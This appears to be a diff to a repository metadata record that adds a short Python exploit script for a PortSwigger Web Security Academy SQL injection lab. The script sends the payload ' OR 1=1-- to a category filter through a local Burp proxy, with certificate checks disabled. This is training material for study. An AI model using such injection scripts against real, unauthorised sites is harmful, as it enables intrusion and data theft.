@@ -11,16 +11,9 @@ source_repo: Web-Security-Academy-Series
 source_path: sql-injection/lab-01/sqli_lab_01.py
 source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-01/sqli_lab_01.py
 source_license: GPL-3.0-or-later
-upstream_hash: 382ba2641d1130b3ee2ddead714d98ab806de9bba7bd42730885da2c6d65a82b
-ingest_hash: abc177905ceec469efd4e635666464789859202b9a95a4207ca7268be241799f
+upstream_hash: eecab758da3888ac1817c7196d3d93bc31e32da97186c046db257679ad0c2d8f
+ingest_hash: 4eb05fb16af7f0cb06fbc83562e735ea0cfe649dc419a4c46c0f82f5c759ab4b
 canonical: false
 flagged_for_review: false
 pending_upstream_hash: ''
-body_md: |-
-  # sqli_lab_01.py
-
-  ```python
-  #!/usr/bin/env python3
-  import requests
-  print('solve')
-  ```
+body_md: "# sqli_lab_01.py\n\n```python\n#!/usr/bin/env python3\n\n\"\"\"\nPython script for Web-Security-Academy SQLi lab 01\nLab URL: https://portswigger.net/web-security/sql-injection/lab-retrieve-hidden-data\n\nSYNOPSIS\n========\n\n::\n\n  ./sqli-01.py https://web-security-academy.net \"' OR 1=1 --\n\nDESCRIPTION\n===========\nSQLi exploit script used to retrieve hidden data.\n    - the URL and the SQLi paylod \n    - takes those two parameters/arguments\nPayload: ' OR 1=1--\nGET /filter?category=Accessories' OR 1=1--\n\n\"\"\"\nimport requests\nimport sys\nimport urllib3\n\n# Disable insecure request warning & run requests through Burp Suite's proxy'\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef exploit_sqli(url, payload: object) -> None:\n    uri = '/filter?category='\n    r = requests.get(url + uri + payload, verify=False, proxies=proxies)\n    if \"Cat Grin\" in r.text:\n        return True\n    else:\n        return False\n\ndef main():\n    try:\n        url = sys.argv[1].strip()\n        payload = sys.argv[2].strip()\n    except IndexError:\n        print(\"[-] Usage: %s <url> <payload>\" % sys.argv[0])\n        print('[-] Example: %s www.example.com \"1=1\"' % sys.argv[0])\n        sys.exit(-1)\n\n    if exploit_sqli(url, payload):\n        print(\"[+] SQL injection successful!\")\n    else:\n        print(\"[-] SQL injection unsuccessful!\")\n\n\nif __name__ == \"__main__\":\n    main()\n```"
